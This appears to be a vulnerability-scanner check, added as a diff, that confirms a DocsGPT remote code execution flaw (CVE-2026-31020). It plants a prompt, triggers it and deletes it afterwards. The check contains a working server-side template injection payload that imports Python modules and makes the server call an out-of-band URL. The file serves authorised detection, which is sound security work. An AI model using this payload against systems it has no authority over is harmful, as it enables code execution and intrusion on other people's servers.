@@ -1,0 +1,136 @@
+# CVE-2026-31020, exploitation proof. Creates a randomly named prompt, renders it once through /stream and deletes it.
+uid: a5f5ea27-e09c-4185-8e91-e4f071208554
+name: "DocsGPT remote code execution through prompt template injection"
+description: |
+  Proves that DocsGPT evaluates code placed in a custom prompt. The test needs an out-of-band server and runs only when
+  destructive checks are allowed, because it writes to the target.
+
+  It creates a prompt under a random name whose template sends one HTTP request to the out-of-band server, asks one question
+  with that prompt (without saving the conversation), then deletes the prompt. The finding is confirmed when the request
+  arrives. No command is run and no existing data is touched.
+cves: [CVE-2026-31020]
+cvss: 9.8
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [docsgpt, python, ssti, rce, intrusive, destructive]
+services: [http, https]
+ports: [7091]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2026-31020"
+  - "https://github.com/PhDg1410/CVE/tree/main/CVE-2026-31020"
+
+steps:
+  - id: init
+    action: set_var
+    var_name: cfg
+    var_value: {status: 0, body: ""}
+
+  - id: config
+    action: http_request
+    method: GET
+    path: "/api/config"
+    port: "{{port}}"
+    tls_insecure: true
+    timeout_secs: 10
+    condition: "oob_enabled"
+    store_as: cfg
+
+  - id: init-tok
+    action: set_var
+    var_name: tok
+    var_value: {status: 0, body: ""}
+
+  - id: token
+    action: http_request
+    method: GET
+    path: "/api/generate_token"
+    port: "{{port}}"
+    tls_insecure: true
+    timeout_secs: 10
+    condition: 'cfg.status == 200 && cfg.body.contains("session_jwt")'
+    store_as: tok
+
+  - id: prepare
+    action: script
+    store_as: pl
+    condition: "oob_enabled"
+    code: |
+      let c = if cfg.status == 200 { cfg.body } else { "" };
+      let is_dg = c.contains("\"requires_auth\"") && c.contains("\"auth_type\"");
+      let auth = "";
+      let m = eregmatch("\"token\"\\s*:\\s*\"([A-Za-z0-9._-]+)\"", tok.body);
+      if type_of(m) == "array" && m.len() > 1 { auth = "Bearer " + m[1]; }
+      let open = "{" + "{";
+      let close = "}" + "}";
+      let tpl = open + " cycler.__init__.__globals__.__builtins__.__import__('urllib.request').request.urlopen('" + oob_url + "') " + close;
+      #{ ready: is_dg && (c.contains("\"requires_auth\":false") || c.contains("\"requires_auth\": false") || auth != ""), auth: auth, tpl: tpl }
+
+  - id: init-created
+    action: set_var
+    var_name: created
+    var_value: {status: 0, body: ""}
+
+  - id: create-prompt
+    action: http_request
+    method: POST
+    path: "/api/create_prompt"
+    port: "{{port}}"
+    tls_insecure: true
+    headers:
+      Content-Type: "application/json"
+      Authorization: "{{pl.auth}}"
+    body: '{"name":"noctis-{{oob_token}}","content":"{{pl.tpl}}"}'
+    timeout_secs: 15
+    condition: "oob_enabled && pl.ready"
+    store_as: created
+
+  - id: prompt-id
+    action: script
+    store_as: pid
+    condition: "oob_enabled"
+    code: |
+      let m = eregmatch("\"id\"\\s*:\\s*\"([0-9a-f-]{8,40})\"", created.body);
+      if created.status == 200 && type_of(m) == "array" && m.len() > 1 { m[1] } else { "" }
+
+  - id: render
+    action: http_request
+    method: POST
+    path: "/stream"
+    port: "{{port}}"
+    tls_insecure: true
+    headers:
+      Content-Type: "application/json"
+      Authorization: "{{pl.auth}}"
+    body: '{"question":"noctis","prompt_id":"{{pid}}","isNoneDoc":true,"save_conversation":false}'
+    timeout_secs: 30
+    condition: 'oob_enabled && pid != ""'
+
+  - id: wait-callback
+    action: wait_oob
+    oob_timeout_secs: 10
+    store_as: oob_result
+    condition: 'oob_enabled && pid != ""'
+    on_success:
+      finding:
+        title: "DocsGPT remote code execution through prompt template injection"
+        description: "A template placed in a custom prompt executed on the DocsGPT server and sent a request to the out-of-band server."
+        remediation: "Upgrade DocsGPT to 0.16.0 or later, and enable authentication."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "out-of-band request received from the prompt template"
+
+  - id: delete-prompt
+    action: http_request
+    method: POST
+    path: "/api/delete_prompt"
+    port: "{{port}}"
+    tls_insecure: true
+    headers:
+      Content-Type: "application/json"
+      Authorization: "{{pl.auth}}"
+    body: '{"id":"{{pid}}"}'
+    timeout_secs: 15
+    condition: 'oob_enabled && pid != ""'
